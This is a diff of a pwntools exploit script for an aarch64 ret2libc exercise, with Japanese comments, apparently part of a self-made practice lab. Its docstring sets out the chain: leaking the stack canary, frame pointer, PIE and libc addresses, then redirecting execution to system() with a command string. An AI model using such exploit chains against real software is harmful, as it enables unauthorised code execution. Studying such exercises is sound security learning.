@@ -8,10 +8,10 @@ def run_level10() -> bool:
     """read() から libc を漏らして ret2libc。x86_64 版 Lv3 の「libc に落とす」に相当する。
 
     1) 257 バイトで canary[1..7] と x29（スタック）を同時に漏らす（13 バイト）
-       x29 は main のフレームポインタで、buf = x29 + 8
+       x29 は main のフレームポインタで、buf = x29 - 280（x29 はログ用に読むだけ）
     2) 272 バイトで x30（PIE）を漏らす
     3) 288 バイトで buf+288（main の保存 x30 = libc の戻り先）を漏らす
-    4) gadget_set_x0 で x0=buf（コマンド文字列）, x30=system にして system(cmd) を呼ぶ
+    4) gadget_set_x0 で x0=cmd_lv10（.data のコマンド文字列）, x30=system にして system(cmd) を呼ぶ
     """
     elf = ELF("./hello_aarch64_read", checksec=False)
     libc = ELF(LIBC_PATH, checksec=False)
@@ -26,7 +26,7 @@ def run_level10() -> bool:
             continue
         canary = b"\x00" + leak[:7]
         # スタック上のバッファを指す必要はない。引数はバイナリ内の文字列（.data の
-        # cmd_rop）を使う。x29 はログ用に読むだけ。
+        # cmd_lv10）を使う。x29 はログ用に読むだけ。
         buf = int.from_bytes(leak[7:13], "little")
 
         # 2) x30 -> PIE
